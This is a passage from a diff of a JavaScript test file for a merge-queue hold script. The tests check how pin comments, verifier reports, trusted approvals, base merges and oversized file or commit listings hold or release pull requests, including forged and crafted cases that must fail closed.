   assert.match(linkHold(record(5, "refs"), "<!-- Refs: #5 -->", closes(), "o/r"), /it refs no issue/);
   assert.match(linkHold(record(5, "refs"), "Refs: #6\nRefs: #7", closes(), "o/r"), /it refs #6, #7, and the pass judged #5/);
   assert.match(linkHold(record(5, "refs"), "Refs: x/y#5", closes(), "o/r"), /it refs no issue/);
-  // A pass judged as a Refs slice never covers a body that closes the issue,
-  // with other issues or alone.
   assert.match(linkHold(record(5, "refs"), "Closes #5, #6", closes(5, 6), "o/r"), /it closes #5, #6, and the pass judged #5 \(refs\)/);
-  // Closing issues all in another repository drop the judged one.
   const foreign = { number: 5, repository: { nameWithOwner: "x/y" } };
   assert.match(linkHold(record(5, "closes"), "Closes x/y#5", { totalCount: 1, nodes: [foreign] }, "o/r"), /it closes x\/y#5, and the pass judged #5/);
   assert.equal(linkHold(record(5, "closes"), "Closes x/y#5\nCloses #5", { totalCount: 2, nodes: [foreign, ...closes(5).nodes] }, "o/r"), null);
@@ -916,8 +1035,6 @@ test("linkHold binds a pass to the issue and link kind it judged", () => {
   assert.match(linkHold(record(5), "Closes #5", { totalCount: 11, nodes: [] }, "o/r"), /closing issues could not be read/);
 });
 
-// ci-status writes [filename, previous_filename, status]; an older line has
-// no status, which holds a manifest.
 test("changeOf reads a files line with and without its status", () => {
   assert.deepEqual(changeOf(["a.md", null, "modified"]), { path: "a.md", previous: null, status: "modified" });
   assert.deepEqual(changeOf(["b.md", "a.md", "renamed"]), { path: "b.md", previous: "a.md", status: "renamed" });
@@ -926,8 +1043,6 @@ test("changeOf reads a files line with and without its status", () => {
   assert.throws(() => changeOf("a.md"), /does not read/);
 });
 
-// The merge queue's FAIL check: babysit_verify_evidence.py's report for the
-// head, as ci-status runs that reader from main's checkout.
 const PASS_RUN = {
   id: 11,
   path: ".github/workflows/pr-verify.yml",
@@ -960,9 +1075,6 @@ test("evidenceHold holds a report it cannot read, or one for another head", () =
   }
 });
 
-// GitHub turns auto-merge off only on a push by someone without write access,
-// so a lane push after enable-auto-merge armed the pull request leaves the
-// arm on: the queue holds the pushed head, which the pin does not name.
 const pinRow = (sha, at) => ({ id: 3, node_id: "IC_7", user: { login: "melodic-automation-lanes[bot]", id: 9, type: "Bot" }, body: `<!-- babysit-merge-pin sha=${sha} rung=C2 -->\nArmed.`, created_at: at, author_association: "NONE" });
 const PIN_HELD = /^::error::#99: its head is not fedcba9876543210fedcba9876543210fedcba98, the head the lanes App pinned when it armed auto-merge, so the arm's checks never judged this head;/m;
 
@@ -970,12 +1082,10 @@ test("in the merge queue, a lane push after the arm holds the pushed head the pi
   const pushed = await queued(report(null), [pinRow(HEAD, "2026-10-23T09:00:00Z"), pinRow(OLD, "2026-10-23T10:00:00Z")]);
   assert.equal(pushed.code, 1, pushed.out);
   assert.match(pushed.out, PIN_HELD);
-  // The pin naming the head, or no pin at all, holds nothing.
   for (const reviews of [[pinRow(OLD, "2026-10-23T09:00:00Z"), pinRow(HEAD, "2026-10-23T10:00:00Z")], []]) {
     const through = await queued(report(null), reviews);
     assert.equal(through.code, 0, through.out);
   }
-  // A person's pin comment is no pin.
   const forged = await queued(report(null), [{ ...pinRow(OLD, "2026-10-23T10:00:00Z"), user: { login: "someone", id: 8, type: "User" } }]);
   assert.equal(forged.code, 0, forged.out);
 });
@@ -989,8 +1099,6 @@ test("in the merge queue, a trusted approval of the pushed head lifts the pin ho
   assert.doesNotMatch(event.out, PIN_HELD);
 });
 
-// enable-auto-merge's pinMoved disarms on an edited pin only on its next
-// run, so the queue holds one too, whatever head its first line names now.
 const PIN_EDITED = /^::error::#99: the lanes App's newest pin comment was edited, or its edit time did not read, so the head its arm judged does not read;/m;
 
 test("in the merge queue, an edited pin holds even when it names the head", async () => {
@@ -998,13 +1106,11 @@ test("in the merge queue, an edited pin holds even when it names the head", asyn
   const edited = await ci(["docs/a.md"], { reviews: pinned, options: { node: { lastEditedAt: "2026-10-23T11:00:00Z" } }, queue: { verdicts: [QUEUE_PASS], link: QUEUE_LINK, evidence: report(null) } });
   assert.equal(edited.code, 1, edited.out);
   assert.match(edited.out, PIN_EDITED);
-  // An edit time that does not read holds the same.
   for (const options of [{ fail: "edited" }, { node: null }, { node: {} }]) {
     const unread = await ci(["docs/a.md"], { reviews: pinned, options, queue: { verdicts: [QUEUE_PASS], link: QUEUE_LINK, evidence: report(null) } });
     assert.equal(unread.code, 1, `${JSON.stringify(options)}: ${unread.out}`);
     assert.match(unread.out, PIN_EDITED);
   }
-  // A trusted approval of the head lifts it.
   const lifted = await ci(["docs/a.md"], { reviews: [...pinned, approve], options: { node: { lastEditedAt: "2026-10-23T11:00:00Z" } }, queue: { verdicts: [QUEUE_PASS], link: QUEUE_LINK, evidence: report(null) } });
   assert.equal(lifted.code, 0, lifted.out);
 });
@@ -1014,11 +1120,9 @@ test("pinHold reads the lanes App's newest pin", async () => {
   assert.equal(pinHold(items(), HEAD), null);
   assert.equal(pinHold(items(pinRow(HEAD, "2026-10-23T10:00:00Z")), HEAD), null);
   assert.match(pinHold(items(pinRow(HEAD, "2026-10-23T09:00:00Z"), pinRow(OLD, "2026-10-23T10:00:00Z")), HEAD), /^its head is not fedcba98/);
-  // An edited pin, or one whose edit time was never read, names no head.
   const pin = fromRest(pinRow(HEAD, "2026-10-23T10:00:00Z"));
   assert.match(pinHold([{ ...pin, lastEditedAt: "2026-10-23T11:00:00Z" }], HEAD), /^the lanes App's newest pin comment was edited/);
   assert.match(pinHold([pin], HEAD), /^the lanes App's newest pin comment was edited/);
-  // withPinEdit reads the newest pin's edit time by its node id, and only that pin's.
   const asked = [];
   const github = async (method, path, body) => {
     asked.push([method, path, body.query === COMMENT_EDITED_QUERY, body.variables]);
@@ -1032,6 +1136,25 @@ test("pinHold reads the lanes App's newest pin", async () => {
   assert.equal(PIN_RE.exec(`<!-- babysit-merge-pin sha=${HEAD} -->`)[1], HEAD);
 });
 
+test("a lanes App unpin ends the pin only on a pull request that is not the lanes App's", async () => {
+  const unpinRow = { ...pinRow(HEAD, "2026-10-23T10:00:00Z"), node_id: "IC_8", body: `<!-- babysit-merge-unpin sha=${HEAD} -->\nUnpinned.` };
+  const items = [pinRow(OLD, "2026-10-23T09:00:00Z"), unpinRow].map((row) => ({ ...fromRest(row), lastEditedAt: null }));
+  assert.match(pinHold(items, HEAD) ?? "", /^its head is not fedcba98/, "on the lanes App's own pull request the unpin is ignored and the old pin holds the moved head");
+  assert.equal(pinHold(items, HEAD, { unpins: true }), null, "on a trusted person's pull request the newest unpin ends the pin");
+  const asked = [];
+  const github = async (method, path, body) => {
+    asked.push(body.variables.id);
+    return { data: { node: { lastEditedAt: null } } };
+  };
+  const unread = items.map(({ lastEditedAt, ...item }) => item);
+  assert.match(pinHold(await withPinEdit(github, unread), HEAD) ?? "", /^its head is not fedcba98/, "the lanes App path reads the edit time of the pin it judges");
+  assert.equal(pinHold(await withPinEdit(github, unread, { unpins: true }), HEAD, { unpins: true }), null, "the trusted path reads the edit time of the unpin it judges");
+  assert.deepEqual(asked, ["IC_7", "IC_8"], "each path reads the edit time of the record it judges");
+  const queuedRun = await queued(report(null), [pinRow(OLD, "2026-10-23T09:00:00Z"), unpinRow]);
+  assert.equal(queuedRun.code, 1, queuedRun.out);
+  assert.match(queuedRun.out, PIN_HELD, "the lanes App's queued pull request with a newer unpin is still held on its older pin");
+});
+
 test("in the merge queue, a reader with no FAIL hold lets a passed head through", async () => {
   const { code, out } = await queued(report(null));
   assert.equal(code, 0, out);
@@ -1039,14 +1162,63 @@ test("in the merge queue, a reader with no FAIL hold lets a passed head through"
   assert.match(out, /^#99: no verifier hold: pr-verify passed this head\.$/m);
 });
 
-// Owner decision 2026-11-04, "Hold until re-judged": a stale pass holds in the
-// queue even when the pass is read; an approval of the head lifts it.
+const LANES_USER = { login: "melodic-automation-lanes[bot]", id: 9, type: "Bot" };
+
+test("baselineOnly allows the lanes App's pull request whose files are exactly the configured baseline file", () => {
+  const { baselineOnly } = holdsModule;
+  assert.equal(baselineOnly(LANES_USER, [BASELINE], 9, BASELINE), true);
+  assert.equal(baselineOnly(LANES_USER, [BASELINE], "9", BASELINE), true);
+  for (const files of [[BASELINE, "docs/a.md"], ["docs/a.md", BASELINE], [BASELINE, "docs/upstream/old.json"], ["docs/upstream/claude-code.md"], [], null, [BASELINE.toUpperCase()]]) {
+    assert.equal(baselineOnly(LANES_USER, files, 9, BASELINE), false, JSON.stringify(files));
+  }
+  for (const file of [undefined, null, "", 7]) {
+    assert.equal(baselineOnly(LANES_USER, [BASELINE], 9, file), false, String(file));
+  }
+  for (const [author, appId] of [
+    [{ ...LANES_USER, type: "User" }, 9],
+    [{ ...LANES_USER, login: "melodic-agent[bot]" }, 9],
+    [{ ...LANES_USER, id: 10 }, 9],
+    [{ login: "owner-person", id: 5, type: "User" }, 9],
+    [LANES_USER, undefined],
+    [LANES_USER, ""],
+    [null, 9],
+  ]) {
+    assert.equal(baselineOnly(author, [BASELINE], appId, BASELINE), false, JSON.stringify([author, appId]));
+  }
+});
+
+test("in the merge queue, the lanes App's configured baseline file needs no verifier pass or link", async () => {
+  const lanes = { user: LANES_USER };
+  const passed = await ci([BASELINE], { body: "No related issue: baseline.", pull: lanes, queue: { verdicts: [], link: { record: null, closing: { totalCount: 0, nodes: [] } }, evidence: report("verify:missing") } });
+  assert.equal(passed.code, 0, passed.out);
+  assert.match(passed.out, /^#99: no verifier hold: the lanes App's pull request changes only docs\/upstream\/claude-code-native-surfaces\.min\.json \(merge\.baseline-file\)/m);
+  assert.match(passed.out, /^#99: no pr-verify FAIL hold: the lanes App's pull request changes only/m);
+  for (const [files, pull, baselineFile] of [
+    [[BASELINE, "docs/a.md"], lanes, BASELINE],
+    [[[BASELINE, "docs/upstream/old.json", "renamed"]], lanes, BASELINE],
+    [[BASELINE], { user: { login: "owner-person", id: 5, type: "User" } }, BASELINE],
+    [[BASELINE], { user: { ...LANES_USER, id: 10 } }, BASELINE],
+    [[BASELINE], undefined, BASELINE],
+    [[BASELINE], lanes, null],
+    [[BASELINE], lanes, ""],
+    [[BASELINE], lanes, "docs/upstream/other.json"],
+  ]) {
+    const held = await ci(files, { body: "No related issue: baseline.", pull, baselineFile, queue: { verdicts: [], link: { record: null, closing: { totalCount: 0, nodes: [] } }, evidence: report("verify:missing") } });
+    assert.equal(held.code, 1, `${JSON.stringify([files, pull, baselineFile])}: ${held.out}`);
+    assert.match(held.out, /^::error title=pr-verify hold::#99: pr-verify's reader refuses this head's pass \(verify:missing\)/m);
+    assert.doesNotMatch(held.out, /changes only docs\/upstream/);
+  }
+  const veto = { user: { login: "owner-person", id: 5, type: "User" }, body: "do not merge", created_at: "2026-10-23T11:00:00Z", author_association: "OWNER" };
+  const commented = await ci([BASELINE], { pull: lanes, reviews: [veto], queue: { verdicts: [], link: { record: null, closing: { totalCount: 0, nodes: [] } }, evidence: report(null) } });
+  assert.equal(commented.code, 0, commented.out);
+  assert.match(commented.out, /^#99: no member veto and no hold path\.$/m);
+});
+
 test("in the merge queue, a pass the linked issue changed after holds until pr-verify judges the head again", async () => {
   const { code, out } = await queued(report("verify:spec-changed"));
   assert.equal(code, 1, out);
   assert.match(out, /^#99: no pr-verify FAIL hold: the reader refuses this head only on its pass \(verify:spec-changed\)\.$/m);
   assert.match(out, /#99: pr-verify's pass on this head is stale \(verify:spec-changed\): its linked issue changed after pr-verify judged it; wait for pr-verify to pass it/);
-  // The other pass refusals still leave a read pass standing.
   for (const refusal of ["verify:missing", "verify:untrusted-spec"]) {
     const read = await queued(report(refusal));
     assert.equal(read.code, 0, `${refusal}: ${read.out}`);
@@ -1060,8 +1232,6 @@ test("in the merge queue, a pass refusal with no pass names read holds on that r
   assert.doesNotMatch(refused.out, /pr-verify has not passed this head/);
   const stale = await ci(["docs/a.md"], { queue: { verdicts: [], link: QUEUE_LINK, evidence: report("verify:spec-changed") } });
   assert.match(stale.out, /pr-verify's pass on this head is stale \(verify:spec-changed\)/);
-  // No refusal, one for another head, or a FAIL class (evidenceHold's) keeps
-  // the missing-pass text and never calls a FAIL a pass refusal.
   for (const evidence of [report(null), report("verify:spec-changed", { head: OLD }), report("verify:fail")]) {
     const missing = await ci(["docs/a.md"], { queue: { verdicts: [], link: QUEUE_LINK, evidence } });
     assert.equal(missing.code, 1, missing.out);
@@ -1079,7 +1249,6 @@ test("in the merge queue, a FAIL the reader counts holds a passed head", async (
   assert.equal(code, 1, out);
   assert.match(out, /::error title=pr-verify hold::#99: pr-verify's reader refuses this head \(verify:fail: fails at the head\); push a new head/);
   assert.doesNotMatch(out, /no pr-verify FAIL hold/);
-  // A verifier hold is not a body hold: no untitled error line.
   assert.doesNotMatch(out, /^::error::/m);
   assert.match(out, /^#99: no member veto and no hold path\.$/m);
 });
@@ -1097,6 +1266,31 @@ test("in the merge queue, a trusted approval of the head lifts a FAIL hold", asy
   assert.match(out, /^#99: no pr-verify FAIL hold: owner-person approved this head, which lifts 'pr-verify's reader refuses this head \(verify:repeated-fail: why\)'\.$/m);
 });
 
+test("with merge.verify-approval-lift off, a trusted approval of the head lifts no FAIL or verifier hold, and says so", async () => {
+  const switches = { PATH_HOLDS: "true", PIN_HOLDS: "true" };
+  const fail = { head: HEAD, refusal: "verify:fail", detail: "criterion 2 unmet" };
+  const held = await ci(["docs/a.md"], { reviews: [approve], queue: { verdicts: [QUEUE_PASS], link: QUEUE_LINK, evidence: fail }, switches });
+  assert.equal(held.code, 1, held.out);
+  assert.match(held.out, /^::error title=pr-verify hold::#99: pr-verify's reader refuses this head \(verify:fail: criterion 2 unmet\); push a new head for pr-verify to judge, after which enable-auto-merge arms it again, then re-queue\.$/m);
+  assert.match(held.out, /^#99: approval lifts are off \(merge\.verify-approval-lift\), so owner-person's approval of this head lifts nothing: pr-verify's reader refuses this head/m);
+  assert.doesNotMatch(held.out, /which lifts/);
+  const unverified = await ci(["docs/a.md"], { reviews: [approve], queue: { verdicts: [], link: QUEUE_LINK, evidence: { head: HEAD, refusal: null } }, switches });
+  assert.equal(unverified.code, 1, unverified.out);
+  assert.match(unverified.out, /^::error title=pr-verify hold::#99: pr-verify has not passed this head; wait for pr-verify to pass it, after which enable-auto-merge arms it again, then re-queue\.$/m);
+  const lifted = await ci(["docs/a.md"], { reviews: [approve], queue: { verdicts: [QUEUE_PASS], link: QUEUE_LINK, evidence: fail } });
+  assert.equal(lifted.code, 0, `on, the approval lifts as before: ${lifted.out}`);
+});
+
+test("with merge.pin-hold off, a lanes App pin that names another head holds nothing and is logged", async () => {
+  const pin = { id: 3, user: { login: "melodic-automation-lanes[bot]", id: 9, type: "Bot" }, created_at: "2026-10-23T09:00:00Z", body: `<!-- babysit-merge-pin sha=${"b".repeat(40)} -->` };
+  const queue = { verdicts: [QUEUE_PASS], link: QUEUE_LINK, evidence: { head: HEAD, refusal: null } };
+  const off = await ci(["docs/a.md"], { reviews: [pin], queue, switches: { PATH_HOLDS: "true", VERIFY_APPROVAL_LIFT: "true" } });
+  assert.equal(off.code, 0, off.out);
+  assert.match(off.out, /^#99: pin holds are off \(merge\.pin-hold\), so nothing holds it for this: /m);
+  const on = await ci(["docs/a.md"], { reviews: [pin], queue });
+  assert.equal(on.code, 1, on.out);
+});
+
 test("in the merge queue, an approval of another head lifts no FAIL hold", async () => {
   const { code, out } = await queued(report("verify:earlier-fail"), [{ ...approve, commit_id: OLD }]);
   assert.equal(code, 1, out);
@@ -1111,41 +1305,22 @@ test("in the merge queue, a missing or unreadable reader report holds", async ()
   }
 });
 
-// A hold path's approval survives a base merge (the churn measured on
-// #10224): a trusted person's approving review of a head lifts a later head
-// only when every commit since is a merge of commits the base holds
-// (baseMergesOnly) and the net change against the base's tip is the same
-// over every file (sameNetChange), or the merges brought exactly the base's
-// changes (exactBaseCarry). The base is read once by its full ref (baseTip),
-// and every compare against it names its tip commit. A label removal never
-// lifts a hold path, and a dismissed approval counts only when GitHub
-// dismissed it as stale on a base merge's push. Every adversarial shape
-// keeps the hold.
 const HELD = ".github/actions/resolve-config/live-config.test.mjs";
 const HELD_PATCH = { filename: HELD, status: "modified", patch: "@@ -1 +1 @@\n-a\n+b" };
 const OTHER_HELD = { filename: ".github/actions/resolve-config/resolve.test.mjs", status: "modified", patch: "@@ -1 +1 @@\n-c\n+d" };
 const HELPER = { filename: "scripts/helper.sh", status: "modified", patch: "@@ -1 +1 @@\n-x\n+y" };
 const APPROVED_AT = "2026-10-27T23:26:14Z";
 const OTHER = "7".repeat(40);
-// The base branch's tip commit, which `refs/heads/main` resolves to.
 const TIP = "3".repeat(40);
 const review = (state, commit, at = APPROVED_AT, id = 5, type = "User") => ({ id: 41, user: { login: id === 5 ? "owner-person" : "someone", id, type }, state, commit_id: commit, submitted_at: at });
-// The merge bases of the approved head and of the head with the base's tip.
 const MB_OLD = "1".repeat(40);
 const MB_HEAD = "2".repeat(40);
 const merged = (files) => ({ files, merge_base_commit: { sha: MB_HEAD }, commits: [{ sha: OLD, parents: [{ sha: MAIN }] }, { sha: HEAD, parents: [{ sha: OLD }, { sha: MAIN }] }], total_commits: 2 });
 const atOld = (files = [HELD_PATCH]) => ({ files, merge_base_commit: { sha: MB_OLD }, commits: [{ sha: OLD, parents: [{ sha: MAIN }] }], total_commits: 1 });
-// What the merges brought into the approved head (compare OLD...HEAD), and
-// what the base changed over the same range (compare MB_OLD...MB_HEAD).
 const BASE_DOC = { filename: "docs/base.md", status: "modified", patch: "@@ -1 +1 @@\n-p\n+q" };
 const brought = (files = [BASE_DOC], extra = {}) => ({ status: "ahead", behind_by: 0, files, commits: [{ sha: MAIN }, { sha: HEAD }], total_commits: 2, ...extra });
 const baseRange = (files = [BASE_DOC], extra = {}) => ({ status: "ahead", behind_by: 0, files, commits: [{ sha: MB_HEAD }], total_commits: 1, ...extra });
 const ranges = (merges = brought(), based = baseRange()) => ({ [`${OLD}...${HEAD}`]: merges, [`${MB_OLD}...${MB_HEAD}`]: based });
-// The owner's decision Q10 of 2026-10-28: an approval of OLD carries to HEAD
-// when the diff OLD...HEAD touches no hold path, whatever the commits since
-// are. Each case below fails the base-merge carry, but what OLD...HEAD
-// brought (its `across`: docs/base.md alone) touches no hold path and no
-// file a hold path loads, so the approval carries.
 const UNGATED_CARRIES = new Set([
   "a base that changed a file the merges did not bring",
   "a crafted merge whose second parent the base does not hold",
@@ -1155,40 +1330,42 @@ const UNGATED_CARRIES = new Set([
   "a merge whose parents are not commit objects",
   "a non-merge commit after the approval",
 ]);
-// A recursive tree answer: each entry [path, mode].
 const treeOf = (entries, extra = {}) => ({ truncated: false, tree: entries.map(([path, mode = "100644"]) => ({ path, mode, type: "blob", sha: "b".repeat(40) })), ...extra });
 const FILES_AT = [["docs/base.md"], [".github/actions/collect-base-activity/collect-base-activity.test.mjs"], [".github/actions/resolve-config/live-config.test.mjs"], ["scripts/helper.sh"], ["scripts/lib.mjs"]];
-// The trees of the head and of its merge base with the tip, which the exact
-// carry reads for file modes.
 const trees = (head = treeOf(FILES_AT), base = treeOf(FILES_AT)) => ({ [HEAD]: head, [MB_HEAD]: base });
 const liftWorld = ({
   reviews = [review("APPROVED", OLD)],
   compares = { [OLD]: atOld(), [HEAD]: merged([HELD_PATCH]) },
-  // The two range compares the exact carry reads, consistent by default.
   across = ranges(),
   modes = trees(),
-  // The pull request's base branch and the repository's default branch.
   base = "main",
   defaultBranch = "main",
   fork = false,
-  // The issue timeline, read for the review_dismissed events.
   timeline = [],
-  // The base's answer per merged parent against its tip.
   bases = { [MAIN]: "ahead" },
   tip = TIP,
-  // The pull request's own count of changed files; the head compare's by default.
   changed = null,
-  // A label history and push history the earlier reader bound a removal by,
-  // served so a test proves no reader counts them now.
   events = [],
   activity = [push(HEAD, "2026-10-27T23:32:00Z"), push(OLD, "2026-10-27T23:00:00Z")],
   fail = "",
+  diffs = {},
 } = {}) => {
   const reads = [];
-  const github = async (method, path) => {
-    reads.push(path);
+  const github = async (method, path, body, headers = {}) => {
+    reads.push(headers.Accept === DIFF ? `diff ${path}` : path);
     assert.equal(method, "GET");
     if (fail && path.includes(fail)) throw new Error(`${fail} failed`);
+    if (headers.Accept === DIFF) {
+      const [, from, head] = /^\/repos\/owner\/repo\/compare\/([0-9a-f]{40})\.\.\.([0-9a-f]{40})$/.exec(path) ?? [];
+      const key = from === TIP ? head : `${from}...${head}`;
+      if (key in diffs) return diffs[key];
+      throw new Error(`unexpected diff read ${path}`);
+    }
+    const paged = /^(\/repos\/owner\/repo\/compare\/[^?]+)\?per_page=100&page=([0-9]+)$/.exec(path);
+    const page = paged ? Number(paged[2]) : 0;
+    if (paged) path = paged[1];
+    const cut = (answer) =>
+      Array.isArray(answer?.commits) ? { ...answer, commits: page ? answer.commits.slice((page - 1) * 100, page * 100) : answer.commits.slice(0, 250) } : answer;
     if (path === "/repos/owner/repo/pulls/99") return { head: { sha: HEAD, ref: "fix/cost", repo: { full_name: fork ? "someone/repo" : REPO } }, base: { ref: base }, changed_files: changed ?? compares[HEAD]?.files?.length };
     if (path === "/repos/owner/repo") {
       if (defaultBranch === null) throw new Error("the repository did not read");
@@ -1204,15 +1381,13 @@ const liftWorld = ({
     const parent = new RegExp(`^/repos/owner/repo/compare/([0-9a-f]{40})\\.\\.\\.${TIP}$`).exec(path);
     if (parent) return { status: bases[parent[1]] ?? "diverged" };
     const compare = new RegExp(`^/repos/owner/repo/compare/${TIP}\\.\\.\\.([0-9a-f]{40})$`).exec(path);
-    if (compare && compare[1] in compares) return compares[compare[1]];
+    if (compare && compare[1] in compares) return cut(compares[compare[1]]);
     const range = /^\/repos\/owner\/repo\/compare\/([0-9a-f]{40}\.\.\.[0-9a-f]{40})$/.exec(path);
-    if (range && range[1] in across) return across[range[1]];
+    if (range && range[1] in across) return cut(across[range[1]]);
     throw new Error(`unexpected read ${path}`);
   };
   return { github, reads };
 };
-// main over `files` with liftWorld's reads; `reviews` also go in the
-// discussion file, as ci-status writes it.
 async function lifting(world, { files = [HELD], reviews = [], queue = false } = {}) {
   const dir = tempDir("merge-holds-lift-");
   writeFileSync(join(dir, "body"), "Closes #40");
@@ -1230,7 +1405,7 @@ async function lifting(world, { files = [HELD], reviews = [], queue = false } = 
   const log = console.log;
   console.log = (line) => lines.push(line);
   try {
-    const code = await main(argv, { env: { GITHUB_REPOSITORY: REPO, BASE_SHA: BASE }, github: world.github });
+    const code = await main(argv, { env: { GITHUB_REPOSITORY: REPO, BASE_SHA: BASE, ...SWITCHES_ON }, github: world.github });
     return { code, out: lines.join("\n") };
   } finally {
     console.log = log;
@@ -1247,21 +1422,102 @@ test("an approval of an earlier head lifts a hold path over a later base merge, 
     const run = await lifting(world);
     assert.equal(run.code, 0, `${name}: ${run.out}`);
     assert.match(run.out, /owner-person approved an earlier head whose every change since is a base merge, which lifts its hold path/, name);
-    // The base is resolved once by its full ref; no compare names the branch.
     assert.equal(world.reads.filter((path) => path.includes("/git/ref/")).length, 1, name);
     assert.ok(world.reads.includes(`/repos/owner/repo/compare/${TIP}...${OLD}`) && world.reads.includes(`/repos/owner/repo/compare/${MAIN}...${TIP}`), world.reads.join(" "));
     assert.ok(!world.reads.some((path) => /\/compare\/(main\.\.\.|.*\.\.\.main$)/.test(path)), world.reads.join(" "));
   }
 });
 
-// The owner's decision on #10596: a trusted person's label removal lifts no
-// hold path, at the head or before a base merge, and a dismissed approval
-// never counts, even one GitHub dismissed as stale on a push. The lanes App
-// put the label on at 23:05; the person removed it at 23:26:14.
+test("an approval carries over a base merge whose compares list 300 files, judged on their two diffs", async () => {
+  const humans = new Set([5]);
+  const capped = (diffs) => liftWorld({ compares: { [OLD]: atOld(LISTED.files), [HEAD]: merged(LISTED.files) }, across: {}, changed: 301, diffs });
+  const same = capped({ [OLD]: DIFF_TEXT, [HEAD]: DIFF_TEXT });
+  assert.deepEqual(await holdsModule.liftersOf(same.github, REPO, 99, HEAD, humans, undefined, { mainTip: TIP }), { lifters: ["owner-person"] });
+  assert.ok(same.reads.includes(`diff /repos/owner/repo/compare/${TIP}...${OLD}`) && same.reads.includes(`diff /repos/owner/repo/compare/${TIP}...${HEAD}`), same.reads.join(" "));
+  const evil = capped({ [OLD]: DIFF_TEXT, [HEAD]: bumped(DIFF_TEXT) });
+  assert.deepEqual(await holdsModule.liftersOf(evil.github, REPO, 99, HEAD, humans, undefined, { mainTip: TIP }), { lifters: [] }, "a merge that changes one line");
+  const short = liftWorld({ compares: { [OLD]: atOld(LISTED.files), [HEAD]: merged(LISTED.files) }, across: {}, changed: 302, diffs: { [OLD]: DIFF_TEXT, [HEAD]: DIFF_TEXT } });
+  assert.deepEqual(await holdsModule.liftersOf(short.github, REPO, 99, HEAD, humans, undefined, { mainTip: TIP }), { lifters: [] }, "a diff naming fewer files than the pull request changes");
+});
+
+test("an approval carries over a base merge whose ranges run past 250 commits, read in pages, and a page cut short carries nothing", async () => {
+  const humans = new Set([5]);
+  const branch = chain(259, MAIN).map((commit, at) => (at === 258 ? { ...commit, sha: OLD } : commit));
+  const then = { ...atOld(), commits: branch, total_commits: 259 };
+  const now = { ...merged([HELD_PATCH]), commits: [...branch, { sha: HEAD, parents: [{ sha: OLD }, { sha: MAIN }] }], total_commits: 260 };
+  const lifts = (compares) => holdsModule.liftersOf(liftWorld({ compares }).github, REPO, 99, HEAD, humans, undefined, { mainTip: TIP });
+  assert.deepEqual(await lifts({ [OLD]: then, [HEAD]: now }), { lifters: ["owner-person"] });
+  assert.deepEqual(await lifts({ [OLD]: then, [HEAD]: { ...now, total_commits: 261 } }), { lifters: [] }, "a page shorter than total_commits");
+});
+
+test("the exact carry judges merges past 300 files on the two ranges' diffs, and fails closed on a diff that differs or does not read", async () => {
+  const humans = new Set([5]);
+  const paths = diffFiles(DIFF_TEXT).flatMap((f) => (f.status === "removed" ? [] : [[f.filename]]));
+  const wide = (diffs) =>
+    liftWorld({
+      ...REPLAY,
+      across: ranges(brought(LISTED.files, { commits: [...chain(259, MAIN), { sha: HEAD }], total_commits: 260 }), baseRange(LISTED.files)),
+      modes: trees(treeOf(paths), treeOf(paths)),
+      diffs,
+    });
+  const lifts = (world) => holdsModule.liftersOf(world.github, REPO, 99, HEAD, humans, undefined, { mainTip: TIP });
+  const same = wide({ [`${OLD}...${HEAD}`]: DIFF_TEXT, [`${MB_OLD}...${MB_HEAD}`]: DIFF_TEXT });
+  assert.deepEqual(await lifts(same), { lifters: ["owner-person"] });
+  assert.ok(same.reads.includes(`diff /repos/owner/repo/compare/${OLD}...${HEAD}`), same.reads.join(" "));
+  assert.deepEqual(await lifts(wide({ [`${OLD}...${HEAD}`]: DIFF_TEXT, [`${MB_OLD}...${MB_HEAD}`]: bumped(DIFF_TEXT) })), { lifters: [] }, "one changed line");
+  assert.deepEqual(await lifts(wide({ [`${OLD}...${HEAD}`]: DIFF_TEXT })), { lifters: [] }, "a diff that does not read");
+  const short = cutShort(DIFF_TEXT, 2);
+  assert.deepEqual(await lifts(wide({ [`${OLD}...${HEAD}`]: short, [`${MB_OLD}...${MB_HEAD}`]: short })), { lifters: [] }, "diffs naming fewer files than the listing");
+});
+
+test("Q10 past 300 files: the push is judged on its diff, and a held file the listing hides past 300 refuses", async () => {
+  const docs = (n, extra = "") => modifiedAs(Array.from({ length: n }, (_, i) => `docs/${i}.md`)) + extra;
+  const many = pushed(Array.from({ length: 300 }, (_, i) => `docs/${i}.md`));
+  const hidden = modifiedAs([".github/workflows/x.yml"]);
+  assert.equal(ungatedSince(many, [], docs(301)), true);
+  assert.equal(approvalCarry(null, null, H0, [], many, null, null, null, [], null, [docs(301), null]), true);
+  for (const [name, diff] of [
+    ["no diff", null],
+    ["a diff that does not parse", "not a diff"],
+    ["a diff naming fewer files than the listing", docs(299)],
+    ["a workflow the listing hides past 300", docs(300, hidden)],
+  ]) {
+    assert.equal(ungatedSince(many, [], diff), false, name);
+  }
+  assert.equal(ungatedSince(many, ["docs/7.md"], docs(301)), false, "a configured hold path inside the diff");
+  const humans = new Set([5]);
+  const world = liftWorld({
+    compares: { [OLD]: atOld(), [HEAD]: { ...merged([HELD_PATCH]), commits: [{ sha: OLD, parents: [{ sha: MAIN }] }, { sha: HEAD, parents: [{ sha: OLD }] }], total_commits: 2 } },
+    across: { [`${OLD}...${HEAD}`]: { ...many, commits: [{ sha: HEAD }] } },
+    diffs: { [`${OLD}...${HEAD}`]: docs(301) },
+  });
+  assert.deepEqual(await holdsModule.liftersOf(world.github, REPO, 99, HEAD, humans, [], { mainTip: TIP }), { lifters: ["owner-person"] });
+  const unread = liftWorld({
+    compares: { [OLD]: atOld(), [HEAD]: { ...merged([HELD_PATCH]), commits: [{ sha: OLD, parents: [{ sha: MAIN }] }, { sha: HEAD, parents: [{ sha: OLD }] }], total_commits: 2 } },
+    across: { [`${OLD}...${HEAD}`]: { ...many, commits: [{ sha: HEAD }] } },
+  });
+  assert.deepEqual(await holdsModule.liftersOf(unread.github, REPO, 99, HEAD, humans, [], { mainTip: TIP }), { lifters: [] }, "a diff that does not read");
+});
+
+test("liftersOf takes main's tip the caller already resolved, and reads it only for another base or no tip", async () => {
+  const humans = new Set([5]);
+  const tipReads = (world) => world.reads.filter((path) => path.includes("/git/ref/")).length;
+  const given = liftWorld({});
+  assert.deepEqual(await holdsModule.liftersOf(given.github, REPO, 99, HEAD, humans, undefined, { mainTip: TIP }), { lifters: ["owner-person"] });
+  assert.equal(tipReads(given), 0, "no REST read of main's tip when the caller passed it in");
+  assert.ok(given.reads.includes(`/repos/owner/repo/compare/${TIP}...${OLD}`), given.reads.join(" "));
+  for (const [name, world, mainTip] of [
+    ["no tip", liftWorld({}), undefined],
+    ["a tip that is not a commit SHA", liftWorld({}), "main"],
+    ["a base other than main", liftWorld({ base: "release", defaultBranch: "release" }), TIP],
